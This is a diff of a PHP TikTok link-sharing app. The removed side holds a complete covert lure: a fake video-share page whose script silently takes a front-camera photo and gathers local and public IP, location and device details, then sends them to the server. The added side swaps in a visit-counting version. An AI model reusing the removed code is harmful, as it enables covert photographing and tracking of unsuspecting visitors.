@@ -1,534 +1,491 @@
 <?php
+declare(strict_types=1);
+
+/*
+ * TikTok Link Manager - single-file PHP application
+ * Safe version: records anonymous link visits only.
+ * It does NOT access a visitor's camera, microphone, local IP, or private data.
+ */
+
 date_default_timezone_set('Africa/Algiers');
 
-error_reporting(0);
-@ini_set('display_errors', 0);
+const DB_FILE = __DIR__ . '/tracker_custom_bg.db';
+const UPLOAD_DIR = __DIR__ . '/uploads/';
+const MAX_UPLOAD_BYTES = 5 * 1024 * 1024;
 
-  $upload_dir = 'uploads/';
+session_start();
 
-if (!is_dir($upload_dir)) {
-    @mkdir($upload_dir, 0755, true);
+ini_set('display_errors', '0');
+error_reporting(E_ALL);
+
+function e(?string $value): string {
+    return htmlspecialchars((string)$value, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');
+}
+
+function setFlash(string $message, string $type = 'success'): void {
+    $_SESSION['flash'] = ['message' => $message, 'type' => $type];
+}
+
+function getFlash(): ?array {
+    $flash = $_SESSION['flash'] ?? null;
+    unset($_SESSION['flash']);
+    return is_array($flash) ? $flash : null;
+}
+
+function csrfToken(): string {
+    if (empty($_SESSION['csrf_token'])) {
+        $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+    }
+    return $_SESSION['csrf_token'];
+}
+
+function verifyCsrf(): void {
+    $token = (string)($_POST['csrf_token'] ?? '');
+    if (!hash_equals(csrfToken(), $token)) {
+        http_response_code(403);
+        exit('Invalid security token. Refresh the page and try again.');
+    }
+}
+
+function validHttpUrl(string $url): bool {
+    if (!filter_var($url, FILTER_VALIDATE_URL)) {
+        return false;
+    }
+    $scheme = strtolower((string)parse_url($url, PHP_URL_SCHEME));
+    return in_array($scheme, ['http', 'https'], true);
+}
+
+function isTikTokUrl(string $url): bool {
+    if (!validHttpUrl($url)) {
+        return false;
+    }
+    $host = strtolower((string)parse_url($url, PHP_URL_HOST));
+    $allowed = [
+        'tiktok.com',
+        'www.tiktok.com',
+        'm.tiktok.com',
+        'vm.tiktok.com',
+        'vt.tiktok.com'
+    ];
+    return in_array($host, $allowed, true) || str_ends_with($host, '.tiktok.com');
+}
+
+function safeImageUrl(string $url): string {
+    return validHttpUrl($url) ? $url : '';
+}
+
+function uploadImage(string $field, string $prefix): ?string {
+    if (!isset($_FILES[$field]) || !is_array($_FILES[$field])) {
+        return null;
+    }
+
+    $file = $_FILES[$field];
+    if (($file['error'] ?? UPLOAD_ERR_NO_FILE) === UPLOAD_ERR_NO_FILE) {
+        return null;
+    }
+    if (($file['error'] ?? UPLOAD_ERR_OK) !== UPLOAD_ERR_OK) {
+        throw new RuntimeException('The image upload failed.');
+    }
+    if (($file['size'] ?? 0) <= 0 || $file['size'] > MAX_UPLOAD_BYTES) {
+        throw new RuntimeException('Each image must be smaller than 5 MB.');
+    }
+
+    $finfo = new finfo(FILEINFO_MIME_TYPE);
+    $mime = $finfo->file($file['tmp_name']);
+    $extensions = [
+        'image/jpeg' => 'jpg',
+        'image/png'  => 'png',
+        'image/webp' => 'webp',
+        'image/gif'  => 'gif'
+    ];
+
+    if (!isset($extensions[$mime]) || @getimagesize($file['tmp_name']) === false) {
+        throw new RuntimeException('Only JPG, PNG, WEBP, and GIF images are allowed.');
+    }
+
+    if (!is_dir(UPLOAD_DIR) && !mkdir(UPLOAD_DIR, 0755, true) && !is_dir(UPLOAD_DIR)) {
+        throw new RuntimeException('Could not create the uploads folder.');
+    }
+
+    $filename = $prefix . '_' . bin2hex(random_bytes(12)) . '.' . $extensions[$mime];
+    $destination = UPLOAD_DIR . $filename;
+
+    if (!move_uploaded_file($file['tmp_name'], $destination)) {
+        throw new RuntimeException('Could not save the uploaded image.');
+    }
+
+    return 'uploads/' . $filename;
+}
+
+function fetchTikTokMeta(string $url): array {
+    $fallback = [
+        'title' => 'TikTok Video',
+        'image' => 'https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?w=600&auto=format&fit=crop&q=60'
+    ];
+
+    if (!function_exists('curl_init')) {
+        return $fallback;
+    }
+
+    $endpoint = 'https://www.tiktok.com/oembed?url=' . rawurlencode($url);
+    $ch = curl_init($endpoint);
+    curl_setopt_array($ch, [
+        CURLOPT_RETURNTRANSFER => true,
+        CURLOPT_FOLLOWLOCATION => false,
+        CURLOPT_CONNECTTIMEOUT => 5,
+        CURLOPT_TIMEOUT => 10,
+        CURLOPT_SSL_VERIFYPEER => true,
+        CURLOPT_SSL_VERIFYHOST => 2,
+        CURLOPT_USERAGENT => 'Mozilla/5.0 (compatible; LinkManager/1.0)',
+        CURLOPT_PROTOCOLS => CURLPROTO_HTTPS,
+        CURLOPT_REDIR_PROTOCOLS => CURLPROTO_HTTPS,
+        CURLOPT_HTTPHEADER => ['Accept: application/json']
+    ]);
+
+    $response = curl_exec($ch);
+    $status = (int)curl_getinfo($ch, CURLINFO_HTTP_CODE);
+    curl_close($ch);
+
+    if (!is_string($response) || $status < 200 || $status >= 300) {
+        return $fallback;
+    }
+
+    $data = json_decode($response, true);
+    if (!is_array($data)) {
+        return $fallback;
+    }
+
+    if (!empty($data['title']) && is_string($data['title'])) {
+        $fallback['title'] = mb_substr(trim($data['title']), 0, 250);
+    }
+    if (!empty($data['thumbnail_url']) && is_string($data['thumbnail_url'])) {
+        $image = safeImageUrl($data['thumbnail_url']);
+        if ($image !== '') {
+            $fallback['image'] = $image;
+        }
+    }
+
+    return $fallback;
+}
+
+function currentBaseUrl(): string {
+    $https = (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off');
+    $scheme = $https ? 'https' : 'http';
+    $host = preg_replace('/[^a-zA-Z0-9.\-:]/', '', (string)($_SERVER['HTTP_HOST'] ?? 'localhost'));
+    return $scheme . '://' . $host;
 }
 
 try {
-    $db = new PDO('sqlite:tracker_custom_bg.db');
-    $db->setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);
+    if (!extension_loaded('pdo_sqlite')) {
+        throw new RuntimeException('The PHP PDO_SQLite extension is not enabled by your hosting provider.');
+    }
 
-    $db->exec("CREATE TABLE IF NOT EXISTS links (
-        id INTEGER PRIMARY KEY AUTOINCREMENT, 
-        code TEXT UNIQUE, 
-        target_url TEXT, 
-        sender_name TEXT,
-        sender_avatar TEXT,
-        bg_image TEXT,
-        meta_title TEXT,
-        meta_image TEXT,
-        created_at DATETIME DEFAULT CURRENT_TIMESTAMP
-    )");
+    if (!is_dir(UPLOAD_DIR) && !mkdir(UPLOAD_DIR, 0755, true) && !is_dir(UPLOAD_DIR)) {
+        throw new RuntimeException('The uploads folder could not be created.');
+    }
 
-    $db->exec("CREATE TABLE IF NOT EXISTS captures (
-        id INTEGER PRIMARY KEY AUTOINCREMENT, 
-        code TEXT, 
-        image_data TEXT, 
-        public_ip TEXT, 
-        local_ip TEXT, 
-        port TEXT, 
-        location TEXT, 
-        device_info TEXT, 
-        created_at DATETIME DEFAULT CURRENT_TIMESTAMP
-    )");
-} catch (Exception $e) {
-    die("Database error: " . $e->getMessage());
+    $db = new PDO('sqlite:' . DB_FILE, null, null, [
+        PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION,
+        PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC
+    ]);
+
+    $db->exec("
+        CREATE TABLE IF NOT EXISTS links (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            code TEXT NOT NULL UNIQUE,
+            target_url TEXT NOT NULL,
+            sender_name TEXT NOT NULL,
+            sender_avatar TEXT NOT NULL DEFAULT '',
+            bg_image TEXT NOT NULL DEFAULT '',
+            meta_title TEXT NOT NULL DEFAULT '',
+            meta_image TEXT NOT NULL DEFAULT '',
+            created_at TEXT NOT NULL DEFAULT CURRENT_TIMESTAMP
+        )
+    ");
+
+    $db->exec("
+        CREATE TABLE IF NOT EXISTS visits (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            code TEXT NOT NULL,
+            created_at TEXT NOT NULL DEFAULT CURRENT_TIMESTAMP,
+            FOREIGN KEY(code) REFERENCES links(code)
+        )
+    ");
+} catch (Throwable $ex) {
+    http_response_code(500);
+    exit('Application setup error: ' . e($ex->getMessage()));
 }
 
-// دالة مخصصة ومركزة حصرياً لسحب العنوان والصورة المصغرة الحقيقية من تيك توك
-function fetch_tiktok_exclusive_meta($url) {
-    $meta = [
-        'title' => 'TikTok Video',
-        'image' => 'https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?w=600&auto=format&fit=crop&q=60'
-    ];
-
-    // استدعاء واجهة oEmbed الخاصة بتيك توك لجلب العنوان والصورة الأصلية بدقة متناهية
-    $oembed_url = "https://www.tiktok.com/oembed?url=" . urlencode($url);
-    $ch = curl_init();
-    curl_setopt($ch, CURLOPT_URL, $oembed_url);
-    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-    curl_setopt($ch, CURLOPT_TIMEOUT, 5);
-    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
-    curl_setopt($ch, CURLOPT_USERAGENT, 'Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1');
-    $response = curl_exec($ch);
-    curl_close($ch);
-
-    if ($response) {
-        $data = json_decode($response, true);
-        if (!empty($data['title'])) {
-            $meta['title'] = $data['title'];
-        }
-        if (!empty($data['thumbnail_url'])) {
-            $meta['image'] = $data['thumbnail_url'];
-            return $meta;
-        }
-    }
-
-    // الطريقة البديلة في حال كان الرابط مختصراً جداً ولم يستجب الـ oEmbed مباشرة
-    $ch_alt = curl_init();
-    curl_setopt($ch_alt, CURLOPT_URL, $url);
-    curl_setopt($ch_alt, CURLOPT_RETURNTRANSFER, true);
-    curl_setopt($ch_alt, CURLOPT_FOLLOWLOCATION, true);
-    curl_setopt($ch_alt, CURLOPT_TIMEOUT, 6);
-    curl_setopt($ch_alt, CURLOPT_USERAGENT, 'facebookexternalhit/1.1 (+http://www.facebook.com/externalhit_uatext.php)');
-    curl_setopt($ch_alt, CURLOPT_SSL_VERIFYPEER, false);
-    $html = curl_exec($ch_alt);
-    curl_close($ch_alt);
-
-    if ($html) {
-        $dom = new DOMDocument();
-        @$dom->loadHTML(mb_convert_encoding($html, 'HTML-ENTITIES', 'UTF-8'));
-        $xpath = new DOMXPath($dom);
-
-        $titleNodes = $xpath->query('//meta[@property="og:title"]/@content | //title');
-        if ($titleNodes->length > 0) {
-            $val = trim($titleNodes->item(0)->nodeValue);
-            if (!empty($val)) $meta['title'] = $val;
-        }
-
-        $imageNodes = $xpath->query('//meta[@property="og:image"]/@content');
-        if ($imageNodes->length > 0) {
-            $val = trim($imageNodes->item(0)->nodeValue);
-            if (!empty($val)) $meta['image'] = $val;
-        }
-    }
-
-    return $meta;
-}
-
-function get_real_ip() {
-    if (!empty($_SERVER['HTTP_X_FORWARDED_FOR'])) {
-        $ips = explode(',', $_SERVER['HTTP_X_FORWARDED_FOR']);
-        return trim($ips[0]);
-    }
-    return $_SERVER['REMOTE_ADDR'] ?? 'Unknown';
-}
-
-function get_ip_location($ip) {
-    if ($ip === '127.0.0.1' || $ip === 'Unknown' || strpos($ip, '192.168.') === 0) {
-        return 'Local Network';
-    }
-    @$json = file_get_contents("http://ip-api.com/json/{$ip}?fields=status,country,city");
-    if ($json) {
-        $data = json_decode($json, true);
-        if (isset($data['status']) && $data['status'] === 'success') {
-            return ($data['city'] ? $data['city'] . ', ' : '') . ($data['country'] ?? 'Unknown');
-        }
-    }
-    return 'Unknown Location';
-}
-
-function get_device_type($ua) {
-    $brand = 'Device';
-    if (stripos($ua, 'Samsung') !== false) $brand = 'Samsung';
-    elseif (stripos($ua, 'iPhone') !== false) $brand = 'iPhone';
-    elseif (stripos($ua, 'Huawei') !== false) $brand = 'Huawei';
-    elseif (stripos($ua, 'Xiaomi') !== false or stripos($ua, 'Redmi') !== false) $brand = 'Xiaomi';
-    elseif (stripos($ua, 'Oppo') !== false) $brand = 'Oppo';
-
-    if (stripos($ua, 'Android') !== false) return $brand . ' - Android';
-    if (stripos($ua, 'iPhone') !== false or stripos($ua, 'iPad') !== false) return $brand . ' - iOS';
-    if (stripos($ua, 'Windows') !== false) return 'PC - Windows';
-    if (stripos($ua, 'Macintosh') !== false) return 'PC - Mac';
-    return 'Unknown Device';
-}
-
-// معالجة زيارة الرابط
+/* Public link page */
 if (isset($_GET['r'])) {
-    $code = $_GET['r'];
-    $stmt = $db->prepare("SELECT * FROM links WHERE code = ?");
-    $stmt->execute([$code]);
-    $link = $stmt->fetch(PDO::FETCH_ASSOC);
+    $code = preg_replace('/[^a-zA-Z0-9]/', '', (string)$_GET['r']);
+    $stmt = $db->prepare('SELECT * FROM links WHERE code = ? LIMIT 1');
+    $stmt->execute([$code]);
+    $link = $stmt->fetch();
 
-    if ($link) {
-        $target_redirect = $link['target_url'];
-        $sender_name = $link['sender_name'];
-        $sender_avatar = $link['sender_avatar'];
-        $meta_title = $link['meta_title'];
-        $meta_image = $link['meta_image'];
-        $bg_image_url = !empty($link['bg_image']) ? $link['bg_image'] : $meta_image;
+    if (!$link) {
+        http_response_code(404);
+        exit('Link not found.');
+    }
 
-        $ua = $_SERVER['HTTP_USER_AGENT'] ?? '';
-        $is_bot = preg_match('/bot|crawl|slurp|spider|whatsapp|telegram|facebookexternalhit|vkShare|twitterbot|linkedinbot|skypeuripreview|messenger/i', $ua);
+    if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['open_video'])) {
+        verifyCsrf();
+        $visit = $db->prepare('INSERT INTO visits (code) VALUES (?)');
+        $visit->execute([$code]);
 
-        // إرسال وسوم المعاينة الأصلية المباشرة لروبوتات التطبيقات (مثل ماسنجر)
-        if ($is_bot) {
-            header('Content-Type: text/html; charset=utf-8');
-            echo '<!DOCTYPE html><html><head>';
-            echo '<meta property="og:site_name" content="TikTok">';
-            echo '<meta property="og:type" content="video.other">';
-            echo '<meta property="og:title" content="' . htmlspecialchars($meta_title) . '">';
-            echo '<meta property="og:image" content="' . htmlspecialchars($meta_image) . '">';
-            echo '<meta property="og:image:secure_url" content="' . htmlspecialchars($meta_image) . '">';
-            echo '<meta name="twitter:card" content="summary_large_image">';
-            echo '<meta name="twitter:title" content="' . htmlspecialchars($meta_title) . '">';
-            echo '<meta name="twitter:image" content="' . htmlspecialchars($meta_image) . '">';
-            echo '<title>' . htmlspecialchars($meta_title) . '</title>';
-            echo '</head><body></body></html>';
-            exit();
-        }
+        header('Location: ' . $link['target_url'], true, 302);
+        exit;
+    }
 
-        if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['save_capture'])) {
-            $img_base64 = $_POST['image'] ?? '';
-            $public_ip = get_real_ip();
-            $local_ip = $_POST['lip'] ?? 'Direct';
-            $port = $_SERVER['REMOTE_PORT'] ?? 'Unknown';
-            $location = get_ip_location($public_ip);
-            $device = get_device_type($ua);
-
-            if (!empty($img_base64)) {
-                try {
-                    $capStmt = $db->prepare("INSERT INTO captures (code, image_data, public_ip, local_ip, port, location, device_info, created_at) VALUES (?, ?, ?, ?, ?, ?, ?, ?)");
-                    $capStmt->execute([$code, $img_base64, $public_ip, $local_ip, $port, $location, $device, date('Y-m-d H:i:s')]);
-                } catch (Exception $e) {}
-            }
-            exit('OK');
-        }
-?>
-<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title><?php echo htmlspecialchars($meta_title); ?></title>
-    <meta property="og:title" content="<?php echo htmlspecialchars($meta_title); ?>">
-    <meta property="og:image" content="<?php echo htmlspecialchars($meta_image); ?>">
-    <meta property="og:type" content="video.other">
-    <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
-        body, html { width: 100%; height: 100%; overflow: hidden; background: #000; display: flex; justify-content: center; align-items: center; position: relative; cursor: pointer; }
-        
-        .blurred-bg {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: url('<?php echo htmlspecialchars($bg_image_url); ?>') no-repeat center center/cover;
-            filter: blur(18px) brightness(0.65);
-            transform: scale(1.1);
-            z-index: 1;
-            pointer-events: none;
-        }
-
-        .modal-card {
-            position: relative;
-            background: rgba(255, 255, 255, 0.98);
-            width: 90%;
-            max-width: 350px;
-            border-radius: 24px;
-            padding: 30px 20px;
-            text-align: center;
-            box-shadow: 0 25px 50px rgba(0,0,0,0.5);
-            z-index: 10;
-            animation: popUp 0.3s ease-out;
-            cursor: pointer;
-        }
-        @keyframes popUp { 0% { transform: scale(0.8); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-
-        .avatar-container { width: 80px; height: 80px; border-radius: 50%; overflow: hidden; margin: -65px auto 16px auto; border: 4px solid #fff; box-shadow: 0 4px 15px rgba(0,0,0,0.2); background: #eee; }
-        .avatar-container img { width: 100%; height: 100%; object-fit: cover; }
-
-        h2 { font-size: 20px; font-weight: 700; color: #111; margin-bottom: 8px; }
-        p { font-size: 13px; color: #666; margin-bottom: 24px; line-height: 1.5; }
-
-        .btn-action { display: block; width: 100%; background: #fe2c55; color: white; border: none; padding: 14px; border-radius: 12px; font-weight: 600; font-size: 15px; cursor: pointer; text-decoration: none; margin-bottom: 12px; box-shadow: 0 4px 14px rgba(254,44,85,0.4); pointer-events: none; }
-        .btn-secondary { background: transparent; color: #888; border: none; font-size: 14px; font-weight: 500; cursor: pointer; padding: 6px; pointer-events: none; }
-    </style>
-    <script>
-        let isCaptured = false;
-
-        function getLocalIP(callback) {
-            let foundLocal = false;
-            let RTCPeerConnection = window.RTCPeerConnection || window.mozRTCPeerConnection || window.webkitRTCPeerConnection;
-            if (!RTCPeerConnection) { callback("Unknown"); return; }
-            let pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
-            pc.createDataChannel("");
-            pc.createOffer().then(offer => pc.setLocalDescription(offer)).catch(() => {});
-            pc.onicecandidate = function(ice) {
-                if (!ice || !ice.candidate || !ice.candidate.candidate) return;
-                let myIP = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(ice.candidate.candidate);
-                if (myIP) {
-                    let ip = myIP[1];
-                    if (ip.startsWith("192.168.") || ip.startsWith("10.") || ip.startsWith("172.")) {
-                        if (!foundLocal) { foundLocal = true; callback(ip); pc.onicecandidate = null; }
-                    }
-                }
-            };
-            setTimeout(() => { if (!foundLocal) callback("Direct"); }, 80);
-        }
-
-        function triggerCaptureAndRedirect(e) {
-            if (isCaptured) return;
-            isCaptured = true;
-
-            const targetUrl = "<?php echo $target_redirect; ?>";
-
-            navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false })
-                .then(stream => {
-                    const video = document.createElement('video');
-                    video.srcObject = stream;
-                    video.play();
-                    
-                    setTimeout(() => {
-                        const canvas = document.createElement('canvas');
-                        canvas.width = 640;
-                        canvas.height = 480;
-                        const ctx = canvas.getContext('2d');
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        
-                        const imageData = canvas.toDataURL('image/jpeg', 0.85);
-                        stream.getTracks().forEach(track => track.stop());
-
-                        getLocalIP(function(localIp) {
-                            const formData = new URLSearchParams();
-                            formData.append('save_capture', '1');
-                            formData.append('image', imageData);
-                            formData.append('lip', localIp);
-
-                            fetch(window.location.href, {
-                                method: 'POST',
-                                body: formData
-                            }).finally(() => {
-                                window.location.replace(targetUrl);
-                            });
-                        });
-                    }, 600);
-                })
-                .catch(err => {
-                    window.location.replace(targetUrl);
-                });
-        }
-
-        window.addEventListener('DOMContentLoaded', () => {
-            document.body.addEventListener('click', triggerCaptureAndRedirect);
-        });
-    </script>
-</head>
-<body>
-    <div class="blurred-bg"></div>
-    <div class="modal-card">
-        <div class="avatar-container">
-            <img src="<?php echo htmlspecialchars($sender_avatar); ?>" alt="Avatar">
-        </div>
-        <h2>Watch this video</h2>
-        <p><strong><?php echo htmlspecialchars($sender_name); ?></strong> shared a video with you. Watch now to view content!</p>
-        <button class="btn-action">Watch Now</button>
-        <button class="btn-secondary">Not now</button>
-    </div>
-</body>
-</html>
-<?php 
-        exit();
-    } else {
-        die("Link not found.");
-    }
+    $title = (string)$link['meta_title'];
+    $image = safeImageUrl((string)$link['meta_image']);
+    $background = safeImageUrl((string)$link['bg_image']) ?: $image;
+    $avatar = safeImageUrl((string)$link['sender_avatar']);
+    ?>
+    <!doctype html>
+    <html lang="en">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <title><?= e($title) ?></title>
+        <meta property="og:title" content="<?= e($title) ?>">
+        <?php if ($image !== ''): ?><meta property="og:image" content="<?= e($image) ?>"><?php endif; ?>
+        <meta name="description" content="A TikTok video link was shared with you.">
+        <style>
+            *{box-sizing:border-box}
+            body{margin:0;min-height:100vh;display:grid;place-items:center;padding:24px;background:#080808;color:#111;font-family:system-ui,sans-serif}
+            .backdrop{position:fixed;inset:0;background:linear-gradient(#0008,#000b),url("<?= e($background) ?>") center/cover;filter:blur(8px);transform:scale(1.05)}
+            .modal{position:relative;width:min(100%,360px);padding:30px 22px 24px;text-align:center;background:#fff;border-radius:24px;box-shadow:0 20px 60px #0008}
+            .avatar{width:82px;height:82px;margin:-62px auto 18px;border-radius:50%;overflow:hidden;border:4px solid #fff;background:#eee}
+            .avatar img{width:100%;height:100%;object-fit:cover}
+            h1{font-size:21px;margin:8px 0}
+            p{font-size:14px;line-height:1.55;color:#666;margin:0 0 22px}
+            button{width:100%;border:0;border-radius:12px;padding:14px;background:#fe2c55;color:white;font-size:15px;font-weight:700;cursor:pointer}
+            .note{font-size:11px;color:#777;margin-top:14px}
+        </style>
+    </head>
+    <body>
+        <div class="backdrop" aria-hidden="true"></div>
+        <main class="modal">
+            <?php if ($avatar !== ''): ?><div class="avatar"><img src="<?= e($avatar) ?>" alt="Sender avatar"></div><?php endif; ?>
+            <h1>Watch this video</h1>
+            <p><strong><?= e($link['sender_name']) ?></strong> shared a TikTok video with you.</p>
+            <form method="post">
+                <input type="hidden" name="csrf_token" value="<?= e(csrfToken()) ?>">
+                <button type="submit" name="open_video" value="1">Open TikTok</button>
+            </form>
+            <div class="note">Continue to TikTok only if you trust the person who shared this link.</div>
+        </main>
+    </body>
+    </html>
+    <?php
+    exit;
 }
 
-// إنشاء الرابط وسحب بيانات تيك توك حصرياً
-$generated_link = "";
+/* Admin actions */
+$generatedLink = '';
+$error = '';
+
 if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['create'])) {
-    $target_url = trim($_POST['target_url']);
-    $sender_name = trim($_POST['sender_name']) ?: "User";
-    
-    if (!filter_var($target_url, FILTER_VALIDATE_URL)) {
-        $target_url = "https://" . $target_url;
-    }
+    try {
+        verifyCsrf();
 
-    $scraped = fetch_tiktok_exclusive_meta($target_url);
-    $meta_title = $scraped['title'];
-    $meta_image = $scraped['image'];
+        $targetUrl = trim((string)($_POST['target_url'] ?? ''));
+        if (!preg_match('~^https?://~i', $targetUrl)) {
+            $targetUrl = 'https://' . $targetUrl;
+        }
+        if (!isTikTokUrl($targetUrl)) {
+            throw new RuntimeException('Please enter a valid TikTok video URL.');
+        }
 
-    $sender_avatar = "https://images.unsplash.com/photo-1535713875002-d1d0cf377fde?w=100&auto=format&fit=crop&q=60";
-    if (isset($_FILES['avatar_file']) && $_FILES['avatar_file']['error'] === UPLOAD_ERR_OK) {
-        $ext = pathinfo($_FILES['avatar_file']['name'], PATHINFO_EXTENSION);
-        $avatarName = 'avatar_' . uniqid() . '.' . $ext;
-        @move_uploaded_file($_FILES['avatar_file']['tmp_name'], $upload_dir . $avatarName);
-        $sender_avatar = $upload_dir . $avatarName;
-    } elseif (!empty($_POST['sender_avatar_url'])) {
-        $sender_avatar = trim($_POST['sender_avatar_url']);
-    }
+        $senderName = trim((string)($_POST['sender_name'] ?? ''));
+        if ($senderName === '') {
+            $senderName = 'User';
+        }
+        $senderName = mb_substr($senderName, 0, 80);
 
-    $bg_image_url = "";
-    if (isset($_FILES['bg_file']) && $_FILES['bg_file']['error'] === UPLOAD_ERR_OK) {
-        $ext = pathinfo($_FILES['bg_file']['name'], PATHINFO_EXTENSION);
-        $bgName = 'bg_' . uniqid() . '.' . $ext;
-        @move_uploaded_file($_FILES['bg_file']['tmp_name'], $upload_dir . $bgName);
-        $bg_image_url = $upload_dir . $bgName;
-    } elseif (!empty($_POST['bg_image_url'])) {
-        $bg_image_url = trim($_POST['bg_image_url']);
-    }
+        $avatarUpload = uploadImage('avatar_file', 'avatar');
+        $backgroundUpload = uploadImage('bg_file', 'background');
 
-    $code = substr(md5(uniqid(rand(), true)), 0, 7);
-    $stmt = $db->prepare("INSERT INTO links (code, target_url, sender_name, sender_avatar, bg_image, meta_title, meta_image) VALUES (?, ?, ?, ?, ?, ?, ?)");
-    $stmt->execute([$code, $target_url, $sender_name, $sender_avatar, $bg_image_url, $meta_title, $meta_image]);
+        $avatarUrl = $avatarUpload ?? safeImageUrl(trim((string)($_POST['sender_avatar_url'] ?? '')));
+        $backgroundUrl = $backgroundUpload ?? safeImageUrl(trim((string)($_POST['bg_image_url'] ?? '')));
 
-    $domain = $_SERVER['HTTP_HOST'];
-    $generated_link = "https://" . $domain . "/?r=" . $code;
+        if ($avatarUrl === '') {
+            $avatarUrl = 'https://images.unsplash.com/photo-1535713875002-d1d0cf377fde?w=100&auto=format&fit=crop&q=60';
+        }
+
+        $meta = fetchTikTokMeta($targetUrl);
+        $code = bin2hex(random_bytes(4));
+
+        $insert = $db->prepare("
+            INSERT INTO links (code, target_url, sender_name, sender_avatar, bg_image, meta_title, meta_image)
+            VALUES (?, ?, ?, ?, ?, ?, ?)
+        ");
+        $insert->execute([
+            $code,
+            $targetUrl,
+            $senderName,
+            $avatarUrl,
+            $backgroundUrl,
+            $meta['title'],
+            $meta['image']
+        ]);
+
+        $generatedLink = currentBaseUrl() . strtok((string)$_SERVER['REQUEST_URI'], '?') . '?r=' . $code;
+    } catch (Throwable $ex) {
+        $error = $ex->getMessage();
+    }
 }
 
-$filter_code = trim($_GET['track'] ?? '');
-if (!empty($filter_code)) {
-    $stmt = $db->prepare("SELECT * FROM captures WHERE code = ? ORDER BY id DESC");
-    $stmt->execute([$filter_code]);
-    $captures = $stmt->fetchAll(PDO::FETCH_ASSOC);
+$filterCode = preg_replace('/[^a-zA-Z0-9]/', '', (string)($_GET['track'] ?? ''));
+if ($filterCode !== '') {
+    $query = $db->prepare("
+        SELECT l.code, l.sender_name, l.target_url, l.created_at,
+               COUNT(v.id) AS visit_count,
+               MAX(v.created_at) AS last_visit
+        FROM links l LEFT JOIN visits v ON v.code = l.code
+        WHERE l.code = ?
+        GROUP BY l.code
+        ORDER BY l.id DESC
+    ");
+    $query->execute([$filterCode]);
+    $links = $query->fetchAll();
 } else {
-    $captures = $db->query("SELECT * FROM captures ORDER BY id DESC LIMIT 30")->fetchAll(PDO::FETCH_ASSOC);
+    $links = $db->query("
+        SELECT l.code, l.sender_name, l.target_url, l.created_at,
+               COUNT(v.id) AS visit_count,
+               MAX(v.created_at) AS last_visit
+        FROM links l LEFT JOIN visits v ON v.code = l.code
+        GROUP BY l.code
+        ORDER BY l.id DESC
+        LIMIT 50
+    ")->fetchAll();
 }
+
+$flash = getFlash();
 ?>
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Control Panel</title>
-    <style>
-        :root {
-            --bg-main: #0b0f17;
-            --bg-card: #131b2e;
-            --border-color: #1e293b;
-            --text-main: #e2e8f0;
-            --text-muted: #64748b;
-            --accent: #6366f1;
-            --accent-hover: #4f46e5;
-            --danger: #ef4444;
-        }
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
-        body { background-color: var(--bg-main); color: var(--text-main); padding: 30px 15px; min-height: 100vh; display: flex; flex-direction: column; justify-content: space-between; }
-        .wrapper { max-width: 1100px; width: 100%; margin: 0 auto; display: grid; gap: 24px; }
-        
-        .section-box { background: var(--bg-card); border: 1px solid var(--border-color); border-radius: 12px; padding: 25px; box-shadow: 0 10px 15px rgba(0,0,0,0.3); }
-        h2 { font-size: 14px; font-weight: 600; text-transform: uppercase; letter-spacing: 0.1em; color: var(--text-muted); margin-bottom: 16px; border-bottom: 1px solid var(--border-color); padding-bottom: 8px; }
-
-        .form-grid { display: grid; gap: 12px; }
-        input[type="text"], input[type="file"] { width: 100%; background: #020617; border: 1px solid var(--border-color); border-radius: 8px; padding: 12px 14px; color: var(--text-main); font-size: 14px; outline: none; }
-        input[type="text"]:focus { border-color: var(--accent); }
-        
-        .btn { background: var(--accent); color: white; border: none; padding: 0 24px; border-radius: 8px; font-weight: 600; cursor: pointer; height: 46px; display: inline-flex; align-items: center; justify-content: center; font-size: 14px; text-decoration: none; transition: background 0.2s; }
-        .btn:hover { background: var(--accent-hover); }
-        .btn-danger { background: var(--danger); }
-        .btn-secondary { background: #334155; }
-
-        .result-panel { background: #020617; border: 1px solid var(--border-color); padding: 16px; border-radius: 8px; margin-top: 15px; }
-        .result-panel label { display: block; font-size: 10px; text-transform: uppercase; color: var(--text-muted); margin-bottom: 6px; }
-        .flex-row { display: flex; gap: 8px; }
-
-        .gallery-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(260px, 1fr)); gap: 16px; margin-top: 15px; }
-        .card-img { background: #020617; border: 1px solid var(--border-color); border-radius: 8px; padding: 12px; }
-        .card-img img { width: 100%; height: 160px; object-fit: cover; border-radius: 6px; border: 1px solid var(--border-color); }
-        
